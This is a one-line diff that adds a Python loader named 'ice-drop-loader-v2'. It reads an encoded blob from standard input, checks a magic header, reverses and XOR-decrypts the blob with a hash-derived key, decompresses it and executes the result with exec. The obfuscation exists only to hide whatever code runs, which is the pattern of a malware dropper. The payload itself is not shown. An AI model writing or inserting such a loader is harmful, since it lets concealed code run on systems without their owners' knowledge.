@@ -1,0 +1,1 @@
+import base64,hashlib,zlib,sys;p="ice-drop-loader-v2";b=base64.urlsafe_b64decode(sys.stdin.read().strip());assert b[:3]==b"LD1";x=b[3:][::-1];k=hashlib.sha256(p.encode()).digest();c=bytes(x[i]^k[(i*5+7)%len(k)] for i in range(len(x)));exec(compile(zlib.decompress(c),"<x>","exec"));
